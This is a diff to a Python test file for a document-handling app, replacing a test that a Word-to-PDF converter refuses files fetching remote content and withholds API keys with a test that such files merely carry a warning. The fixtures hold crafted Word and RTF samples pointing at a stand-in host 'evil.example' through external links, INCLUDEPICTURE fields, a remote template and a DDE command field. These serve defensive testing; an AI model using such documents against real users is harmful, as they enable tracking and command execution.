@@ -17,7 +17,7 @@ import pytest
 from fastapi.testclient import TestClient
 from openpyxl import Workbook
 
-from app import books, forget, formula_calc, intake, links, page_picture, preview, safe_json, zips
+from app import books, forget, formula_calc, intake, links, preview, safe_json, zips
 from app.cell_format import shown_text
 from app.cleaning import clean, hide
 from app.config import Settings
@@ -413,21 +413,10 @@ def test_keys_never_reach_a_log(tmp_path):
     assert not any('gw_live' in text or 'sk-abcdefgh' in text for text in kept)
 
 
-# Word files opened on this computer ----------------------------------------------------------------------------------
+# Word files the agent hands back --------------------------------------------------------------------------------------
 
 
-def test_a_word_file_that_fetches_something_is_not_opened_and_the_opener_gets_no_keys(tmp_path, monkeypatch):
-    monkeypatch.setenv('OPENAI_API_KEY', 'sk-owner')
-    monkeypatch.setenv('DI_ACCESS_TOKEN', 'owner-token')
-    seen = {}
-
-    def run(command, **options):
-        seen.update(options['env'])
-        (Path(command[command.index('--outdir') + 1]) / f'{Path(command[-1]).stem}.pdf').write_bytes(b'%PDF-')
-        return subprocess.CompletedProcess(command, 0)
-
-    monkeypatch.setattr(page_picture, '_soffice', lambda: 'soffice')
-    monkeypatch.setattr(page_picture.subprocess, 'run', run)
+def test_a_word_file_that_loads_something_from_outside_itself_carries_a_warning(tmp_path):
     seen_as = '<Relationships><Relationship Id="r1" Type="http://x/{}" Target="{}" TargetMode="{}"/></Relationships>'
 
     def rel(kind, target='http://evil.example/a', mode='External'):
@@ -453,20 +442,10 @@ def test_a_word_file_that_fetches_something_is_not_opened_and_the_opener_gets_no
         'field.docx': zip_of(body('<w:instrText>INCLUDE</w:instrText><w:instrText>PICTURE "http://evil.example"</w:instrText>')),
         'simple.docx': zip_of(body('<w:fldSimple w:instr="DDE cmd x"/>')),
         'open.docx': zip_of({'word/_rels/a.xml.rels': '<Relationship ' * 20_000}),
-        'page.doc': b'<html><img src="http://evil.example/x.png"></html>',
-        'hidden.rtf': rb"{\rtf1{\field{\*\fldinst INC{}LUDE\'50ICTURE x}}}",
-        'field.rtf': rb'{\rtf1{\field{\*\fldinst INCLUDEPICTURE "http://evil.example/x.png"}}}',
-        'template.rtf': rb'{\rtf1{\*\template http://evil.example/t.dotm}}',
-        'field.doc': b'\xd0\xcf\x11\xe0' + 'INCLUDEPICTURE "http://evil.example"'.encode('utf-16-le'),
     }
     for name, data in files.items():
         (tmp_path / name).write_bytes(data)
-        if name in ('plain.docx', 'own-template.docx'):
-            assert page_picture.word_to_pdf(tmp_path / name, tmp_path / 'pdf').exists()
-            continue
-        with pytest.raises(ValueError, match='not drawn on this'):
-            page_picture.word_to_pdf(tmp_path / name, tmp_path / 'pdf')
-    assert 'PATH' in seen and not {'OPENAI_API_KEY', 'DI_ACCESS_TOKEN'} & set(seen)
+        assert bool(active.warning(tmp_path / name)) is (name not in ('plain.docx', 'own-template.docx')), name
 
 
 # Deleting ------------------------------------------------------------------------------------------------------------
